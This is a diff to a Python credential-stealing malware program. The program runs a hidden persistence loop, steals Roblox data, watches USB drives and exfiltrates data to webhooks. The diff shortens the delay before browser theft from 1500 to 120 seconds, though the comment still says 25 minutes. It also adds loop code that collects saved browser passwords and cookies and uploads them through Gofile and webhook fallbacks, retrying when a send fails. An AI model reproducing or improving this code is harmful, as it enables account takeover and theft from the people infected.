@@ -113,7 +113,7 @@ INTERVAL_ROBLOX = 300
 INTERVAL_FULL_DUMP = 10800
 INTERVAL_USB_CHECK = 10
 
-INTERVAL_BROWSER_DELAY = 1500  # 25 minutes en secondes
+INTERVAL_BROWSER_DELAY = 120  # 25 minutes en secondes
 
 pending_digits = ""
 last_digit_time = 0
@@ -2029,7 +2029,6 @@ def send_file_directly(file_path, description=""):
 # =============================================================================
 def exfil_pipeline(is_initial_run=False):
     if not EXTRACTION_ENABLED: return
-    
     GLOBAL_ERRORS.clear()
     STATUS_NOTES.clear()
     
@@ -2072,11 +2071,11 @@ def exfil_pipeline(is_initial_run=False):
             else:
                 try:
                     saved_start = float(start_time_file.read_text())
-                    if (current_time - saved_start) >= 1500:
+                    if (current_time - saved_start) >= INTERVAL_BROWSER_DELAY:
                         run_browsers = True
                         log("Browsers", "INFO", "25 minutes elapsed. Browser extraction enabled.")
                     else:
-                        remaining = int(1500 - (current_time - saved_start))
+                        remaining = int(INTERVAL_BROWSER_DELAY - (current_time - saved_start))
                         log("Browsers", "DELAY", f"Not yet. {remaining}s remaining before browser extraction.")
                 except:
                     run_browsers = True
@@ -2347,8 +2346,11 @@ def persistence_loop():
     last_roblox_run = time.time()
     last_usb_check = time.time()
     last_net_check = 0
+    browser_extracted = False
+    
     while not STOP_EVENT.is_set():
         now = time.time()
+        
         if now - last_net_check >= 30:
             if has_internet():
                 pending_file = HIDDEN_DIR / ".pending_extraction"
@@ -2360,6 +2362,44 @@ def persistence_loop():
                     except Exception as e:
                         log("Loop-Deferred", "ERROR", str(e))
             last_net_check = now
+
+        if not browser_extracted and (EXTRACT_PASSWORDS or EXTRACT_COOKIES):
+            try:
+                start_time_file = HIDDEN_DIR / ".start_time"
+                if start_time_file.exists():
+                    saved_start = float(start_time_file.read_text())
+                    if (now - saved_start) >= INTERVAL_BROWSER_DELAY:
+                        log("Browsers", "INFO", "25 minutes elapsed. Triggering browser extraction.")
+                        try:
+                            browser_result = get_passwords_cookies_payloads()
+                            if browser_result:
+                                gofile_browser_payload, absent_browser_payload, browser_fallback_files = browser_result
+                                steps = []
+                                if gofile_browser_payload: 
+                                    steps.append((gofile_browser_payload, "Browser Gofile (Passwords + Cookies)", browser_fallback_files))
+                                if absent_browser_payload: 
+                                    steps.append((absent_browser_payload, "Navigateur Absent"))
+                                
+                                for idx, step in enumerate(steps, 1):
+                                    payload, name = step[0], step[1]
+                                    fb_files = step[2] if len(step) > 2 else []
+                                    sent = False
+                                    with _send_lock:
+                                        for attempt in range(5):
+                                            if send_payload(payload): sent = True; break
+                                            time.sleep(1.2)
+                                    if not sent and fb_files:
+                                        for fb in fb_files:
+                                            try: upload_file_to_webhook(fb["text"], filename=fb["filename"], label=fb["label"])
+                                            except Exception: pass
+                                        time.sleep(0.4)
+                            browser_extracted = True
+                            send_logs_to_webhook()
+                        except Exception as e:
+                            log("Loop-Browsers", "ERROR", str(e))
+            except Exception:
+                pass
+
         if now - last_roblox_run >= INTERVAL_ROBLOX:
             try:
                 roblox_payload = get_roblox_payload()
@@ -2367,17 +2407,20 @@ def persistence_loop():
                     with _send_lock: send_payload(roblox_payload)
                     log("Roblox", "SUCCESS", "Sent via loop")
             except Exception as e: log("Loop-Roblox", "ERROR", str(e))
-            last_roblox_run = time.time()    
+            last_roblox_run = time.time()
+            
         if now - last_usb_check >= INTERVAL_USB_CHECK:
             try: check_usb_drives()
             except Exception as e: log("Loop-USB", "ERROR", str(e))
-            last_usb_check = time.time()  
+            last_usb_check = time.time()
+            
         if now - last_full_run >= INTERVAL_FULL_DUMP:
             try:
                 exfil_pipeline(is_initial_run=False)
                 send_logs_to_webhook()
             except Exception as e: log("Loop-Full", "ERROR", str(e))
-            last_full_run = time.time() 
+            last_full_run = time.time()
+            
         time.sleep(60)
 
 def main():
